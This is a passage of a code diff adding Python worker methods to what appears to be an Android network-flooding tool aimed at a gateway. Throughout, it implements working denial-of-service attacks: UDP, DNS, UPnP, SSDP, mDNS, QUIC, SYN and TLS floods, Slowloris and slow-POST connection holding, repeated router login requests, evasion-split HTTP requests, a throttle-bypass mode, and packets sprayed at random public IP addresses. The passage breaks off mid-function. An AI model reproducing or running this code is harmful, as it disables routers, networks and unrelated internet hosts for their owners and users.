+                                self.stats["fuzz"] += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["udp"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("UDP", e)
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["udp"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _dns_worker(self, idx):
+        target = (self.gateway, 53 if self.port == 80 else self.port)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("DNS_Init", e)
+            return
+        local_sent = 0
+        batch_size = 120 if self.throttle_ignore else 30
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    pkt = build_malformed_dns() if (self.enable_fuzzing and random.random() < 0.2) else build_random_dns_query()
+                    try:
+                        sock.sendto(pkt, target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["dns"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["dns"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _upnp_worker(self, idx):
+        target = (self.gateway, 1900 if self.port == 80 else self.port)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("UPnP_Init", e)
+            return
+        local_sent = 0
+        batch_size = 80 if self.throttle_ignore else 25
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    pkt = build_malformed_upnp() if (self.enable_fuzzing and random.random() < 0.25) else build_upnp_soap_payload(self.gateway)
+                    try:
+                        sock.sendto(pkt, target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["upnp"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["upnp"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _ssdp_worker(self, idx):
+        target = ("239.255.255.250", 1900)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM, socket.IPPROTO_UDP)
+            sock.setsockopt(socket.IPPROTO_IP, socket.IP_MULTICAST_TTL, 2)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("SSDP_Init", e)
+            return
+        local_sent = 0
+        batch_size = 80 if self.throttle_ignore else 25
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    pkt = build_malformed_ssdp() if (self.enable_fuzzing and random.random() < 0.2) else build_ssdp_msearch()
+                    try:
+                        sock.sendto(pkt, target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["ssdp"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["ssdp"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _http_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.5)
+                sock.connect(target)
+                if self.enable_fuzzing and random.random() < 0.2:
+                    sock.sendall(build_malformed_http())
+                    with self.stats_lock:
+                        self.stats["fuzz"] += 1
+                else:
+                    parts = self._get_evasion_request_parts()
+                    for p in parts:
+                        sock.sendall(p)
+                with self.stats_lock:
+                    self.stats["http"] += 1
+                self._record_success()
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+            finally:
+                self._safe_close_socket(sock)
+
+    def _connect_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.5)
+                sock.connect(target)
+                parts = self._get_evasion_request_parts()
+                for p in parts:
+                    sock.send(p)
+                with self.stats_lock:
+                    self.stats["connect"] += 1
+                self._record_success()
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+            finally:
+                self._safe_close_socket(sock)
+
+    def _hold_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.8)
+                sock.connect(target)
+                with self.sockets_lock:
+                    self.sockets.append(sock)
+                sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+                for _ in range(5):
+                    if self.stop_flag:
+                        break
+                    sock.send(f"X-k-{random.randint(1, 999)}: {random.randint(1, 999)}\r\n".encode())
+                    with self.stats_lock:
+                        self.stats["hold"] += 1
+                    time.sleep(1.0)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.5)
+            finally:
+                with self.sockets_lock:
+                    if sock in self.sockets:
+                        self.sockets.remove(sock)
+                self._safe_close_socket(sock)
+
+    def _slowloris_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(1.2)
+                sock.connect(target)
+                with self.sockets_lock:
+                    self.sockets.append(sock)
+                sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+                for _ in range(10):
+                    if self.stop_flag:
+                        break
+                    hdr = f"X-a-{random.randint(1,999)}: {random.randint(1,999)}\r\n".encode()
+                    sock.send(hdr)
+                    with self.stats_lock:
+                        self.stats["hold"] += 1
+                    time.sleep(random.uniform(1.0, 2.0))
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.5)
+            finally:
+                with self.sockets_lock:
+                    if sock in self.sockets:
+                        self.sockets.remove(sock)
+                self._safe_close_socket(sock)
+
+    def _slowbody_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(1.5)
+                sock.connect(target)
+                with self.sockets_lock:
+                    self.sockets.append(sock)
+                sock.send(b"POST /login HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\nContent-Length: 65536\r\nContent-Type: application/x-www-form-urlencoded\r\n\r\n")
+                for _ in range(8):
+                    if self.stop_flag:
+                        break
+                    sock.send(b"chunk=1&")
+                    with self.stats_lock:
+                        self.stats["hold"] += 1
+                    time.sleep(1.0)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.5)
+            finally:
+                with self.sockets_lock:
+                    if sock in self.sockets:
+                        self.sockets.remove(sock)
+                self._safe_close_socket(sock)
+
+    def _syn_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.3)
+                sock.setblocking(False)
+                try:
+                    sock.connect(target)
+                except (BlockingIOError, socket.error):
+                    pass
+                with self.stats_lock:
+                    self.stats["syn"] += 1
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+            finally:
+                self._safe_close_socket(sock)
+
+    def _icmp_worker(self, idx):
+        if not (self.has_root or self.has_shizuku):
+            return
+        while not self.stop_flag:
+            try:
+                cmd = f"ping -c 1 -W 1 {self.gateway}"
+                if self.has_shizuku:
+                    self.shizuku(cmd)
+                else:
+                    self.root(cmd)
+                with self.stats_lock:
+                    self.stats["icmp"] += 1
+                if not self.throttle_ignore:
+                    time.sleep(0.01)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                self._record_error("ICMP", e)
+                break
+
+    def _mdns_worker(self, idx):
+        target = ("224.0.0.251", 5353)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM, socket.IPPROTO_UDP)
+            sock.setsockopt(socket.IPPROTO_IP, socket.IP_MULTICAST_TTL, 2)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("mDNS_Init", e)
+            return
+        local_sent = 0
+        batch_size = 100 if self.throttle_ignore else 30
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    try:
+                        sock.sendto(build_mdns_query(), target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["mdns"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["mdns"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _quic_worker(self, idx):
+        target = (self.gateway, 443)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("QUIC_Init", e)
+            return
+        local_sent = 0
+        batch_size = 100 if self.throttle_ignore else 30
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    try:
+                        sock.sendto(build_quic_initial(), target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["quic"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["quic"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _l2_worker(self, idx):
+        if not (self.has_root or self.has_shizuku):
+            self.toast("❌ L2 требует Root/Shizuku!")
+            return
+        cmd = "cmd wifi start-scan"
+        while not self.stop_flag:
+            try:
+                if self.has_shizuku:
+                    self.shizuku(cmd)
+                elif self.has_root:
+                    self.root(cmd)
+                time.sleep(1.0)
+                with self.stats_lock:
+                    self.stats["l2"] += 1
+            except Exception as e:
+                self._record_error("L2", e)
+                break
+
+    def _hold_aggressive_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.8)
+                sock.connect(target)
+                with self.sockets_lock:
+                    self.sockets.append(sock)
+                sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+                for _ in range(20):
+                    if self.stop_flag:
+                        break
+                    sock.send(f"X-k-{random.randint(1, 999)}: {random.randint(1, 999)}\r\n".encode())
+                    with self.stats_lock:
+                        self.stats["hold"] += 1
+                    time.sleep(0.5)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.5)
+            finally:
+                with self.sockets_lock:
+                    if sock in self.sockets:
+                        self.sockets.remove(sock)
+                self._safe_close_socket(sock)
+
+    def _upnp_soap_flood_worker(self, idx):
+        target = (self.gateway, 1900)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("UPnP SOAP Init", e)
+            return
+        local_sent = 0
+        batch_size = 100 if self.throttle_ignore else 50
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    try:
+                        sock.sendto(build_upnp_soap_payload(self.gateway), target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["upnp"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["upnp"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _dns_nxdomain_flood_worker(self, idx):
+        target = (self.gateway, 53)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("NXDOMAIN Init", e)
+            return
+        local_sent = 0
+        batch_size = 120 if self.throttle_ignore else 50
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    try:
+                        sock.sendto(build_random_dns_query(), target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["dns"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["dns"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _5g_api_flood_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.5)
+                sock.connect(target)
+                sock.sendall(build_5g_api_request(self.gateway))
+                with self.stats_lock:
+                    self.stats["api"] += 1
+                self._record_success()
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+            finally:
+                self._safe_close_socket(sock)
+
+    def _dns_recursive_storm_worker(self, idx):
+        target = (self.gateway, 53)
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("Recursive Init", e)
+            return
+        local_sent = 0
+        batch_size = 100 if self.throttle_ignore else 40
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    try:
+                        sock.sendto(build_recursive_dns_query(), target)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["dns"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.0015)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["dns"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _tls_handshake_worker(self, idx):
+        ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+        while not self.stop_flag:
+            s = None
+            try:
+                s = socket.create_connection((self.gateway, 443), timeout=0.8)
+                w = ctx.wrap_socket(s)
+                try:
+                    w.close()
+                except Exception:
+                    pass
+                with self.stats_lock:
+                    self.stats["tls"] += 1
+                self._record_success()
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("TLS", e)
+                try:
+                    if s:
+                        s.close()
+                except Exception:
+                    pass
+
+    def _luci_login_worker(self, idx):
+        target = (self.gateway, self.port if self.port > 0 else 80)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.6)
+                sock.connect(target)
+                sock.sendall(build_luci_login_request(self.gateway))
+                try:
+                    sock.recv(128)
+                except Exception:
+                    pass
+                with self.stats_lock:
+                    self.stats["luci"] += 1
+                self._record_success()
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("LuCI", e)
+            finally:
+                self._safe_close_socket(sock)
+
+    def _conntrack_worker(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("Conntrack Init", e)
+            return
+        local_sent = 0
+        batch_size = 100 if self.throttle_ignore else 40
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    a = random.choice([x for x in range(1, 224) if x not in (10, 127, 169, 172, 192)])
+                    dest = (f"{a}.{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}",
+                            random.randint(1024, 65535))
+                    try:
+                        sock.sendto(CONNTRACK_PAYLOAD, dest)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["ct"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.0015)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["ct"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _airtime_worker(self, idx):
+        targets = [("255.255.255.255", 5353), ("239.255.255.250", 1900), ("255.255.255.255", 137)]
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_BROADCAST, 1)
+            sock.setblocking(False)
+            self._boost_socket(sock)
+            with self.sockets_lock:
+                self.sockets.append(sock)
+        except Exception as e:
+            self._record_error("Airtime Init", e)
+            return
+        local_sent = 0
+        batch_size = 60 if self.throttle_ignore else 25
+        while not self.stop_flag:
+            try:
+                for _ in range(batch_size):
+                    t = random.choice(targets)
+                    try:
+                        sock.sendto(AIRTIME_PAYLOAD, t)
+                        local_sent += 1
+                    except (BlockingIOError, socket.error):
+                        time.sleep(0.001)
+                        break
+                with self.stats_lock:
+                    self.stats["air"] += local_sent
+                local_sent = 0
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                with self.stats_lock:
+                    self.stats["errors"] += 1
+                time.sleep(0.01)
+                break
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["air"] += local_sent
+        self._safe_close_socket(sock)
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _mixed_tcp_worker(self, idx):
+        methods = self._get_mixed_tcp_methods()
+        if not methods:
+            return
+        while not self.stop_flag:
+            m = random.choice(methods)
+            m(idx)
+            time.sleep(0.004)
+
+    def _mixed_udp_worker(self, idx):
+        methods = self._get_mixed_udp_methods()
+        if not methods:
+            return
+        while not self.stop_flag:
+            m = random.choice(methods)
+            for _ in range(random.randint(5, 10)):
+                if self.stop_flag:
+                    return
+                m(idx)
+            time.sleep(0.002)
+
+    def _udp_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            pkt = build_random_dns_query() if self.bypass_mode else random.choice(JUNK_PAYLOADS)
+            sock.sendto(pkt, (self.gateway, self.port))
+            with self.stats_lock:
+                self.stats["udp"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _dns_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            sock.sendto(build_random_dns_query(), (self.gateway, 53))
+            with self.stats_lock:
+                self.stats["dns"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _upnp_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            sock.sendto(build_upnp_soap_payload(self.gateway), (self.gateway, 1900))
+            with self.stats_lock:
+                self.stats["upnp"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _connect_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.4)
+            sock.connect((self.gateway, self.port))
+            for p in self._get_evasion_request_parts():
+                sock.send(p)
+            with self.stats_lock:
+                self.stats["connect"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _http_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.4)
+            sock.connect((self.gateway, self.port))
+            for p in self._get_evasion_request_parts():
+                sock.sendall(p)
+            with self.stats_lock:
+                self.stats["http"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _hold_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.6)
+            sock.connect((self.gateway, self.port))
+            with self.sockets_lock:
+                self.sockets.append(sock)
+            sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\nX-keep: 1\r\n\r\n")
+            time.sleep(0.5)
+            with self.stats_lock:
+                self.stats["hold"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            with self.sockets_lock:
+                if sock in self.sockets:
+                    self.sockets.remove(sock)
+            self._safe_close_socket(sock)
+
+    def _slowloris_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.6)
+            sock.connect((self.gateway, self.port))
+            with self.sockets_lock:
+                self.sockets.append(sock)
+            sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+            for _ in range(3):
+                if self.stop_flag:
+                    break
+                sock.send(f"X-b-{random.randint(1,99)}: a\r\n".encode())
+                time.sleep(0.4)
+            with self.stats_lock:
+                self.stats["hold"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            with self.sockets_lock:
+                if sock in self.sockets:
+                    self.sockets.remove(sock)
+            self._safe_close_socket(sock)
+
+    def _slowbody_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.6)
+            sock.connect((self.gateway, self.port))
+            with self.sockets_lock:
+                self.sockets.append(sock)
+            sock.send(b"POST /login HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\nContent-Length: 1024\r\n\r\ndata=1")
+            time.sleep(0.4)
+            with self.stats_lock:
+                self.stats["hold"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            with self.sockets_lock:
+                if sock in self.sockets:
+                    self.sockets.remove(sock)
+            self._safe_close_socket(sock)
+
+    def _syn_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.3)
+            sock.setblocking(False)
+            try:
+                sock.connect((self.gateway, self.port))
+            except (BlockingIOError, socket.error):
+                pass
+            with self.stats_lock:
+                self.stats["syn"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _icmp_once(self, idx):
+        if not (self.has_root or self.has_shizuku):
+            return
+        try:
+            cmd = f"ping -c 1 -W 1 {self.gateway}"
+            if self.has_shizuku:
+                self.shizuku(cmd)
+            else:
+                self.root(cmd)
+            with self.stats_lock:
+                self.stats["icmp"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+
+    def _mdns_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM, socket.IPPROTO_UDP)
+            sock.setsockopt(socket.IPPROTO_IP, socket.IP_MULTICAST_TTL, 2)
+            sock.setblocking(False)
+            sock.sendto(build_mdns_query(), ("224.0.0.251", 5353))
+            with self.stats_lock:
+                self.stats["mdns"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _ssdp_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM, socket.IPPROTO_UDP)
+            sock.setsockopt(socket.IPPROTO_IP, socket.IP_MULTICAST_TTL, 2)
+            sock.setblocking(False)
+            sock.sendto(build_ssdp_msearch(), ("239.255.255.250", 1900))
+            with self.stats_lock:
+                self.stats["ssdp"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _quic_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            sock.sendto(build_quic_initial(), (self.gateway, 443))
+            with self.stats_lock:
+                self.stats["quic"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _l2_once(self, idx):
+        now = time.time()
+        if now - self._last_l2_time < 1.5:
+            return
+        self._last_l2_time = now
+        try:
+            if self.has_shizuku:
+                self.shizuku("cmd wifi start-scan")
+            elif self.has_root:
+                self.root("cmd wifi start-scan")
+            with self.stats_lock:
+                self.stats["l2"] += 1
+        except Exception as e:
+            self._record_error("L2 (Mixed)", e)
+
+    def _5g_api_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.4)
+            sock.connect((self.gateway, self.port))
+            sock.sendall(build_5g_api_request(self.gateway))
+            with self.stats_lock:
+                self.stats["api"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _tls_once(self, idx):
+        ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+        s = None
+        try:
+            s = socket.create_connection((self.gateway, 443), timeout=0.6)
+            w = ctx.wrap_socket(s)
+            try:
+                w.close()
+            except Exception:
+                pass
+            with self.stats_lock:
+                self.stats["tls"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+            try:
+                if s:
+                    s.close()
+            except Exception:
+                pass
+
+    def _luci_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.4)
+            sock.connect((self.gateway, self.port if self.port > 0 else 80))
+            sock.sendall(build_luci_login_request(self.gateway))
+            with self.stats_lock:
+                self.stats["luci"] += 1
+            self._record_success()
+        except Exception:
+            with self.stats_lock:
+                self.stats["errors"] += 1
+        finally:
+            self._safe_close_socket(sock)
+
+    def _ct_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setblocking(False)
+            a = random.choice([x for x in range(1, 224) if x not in (10, 127, 169, 172, 192)])
+            dest = (f"{a}.{random.randint(1,254)}.{random.randint(1,254)}.{random.randint(1,254)}",
+                    random.randint(1024, 65535))
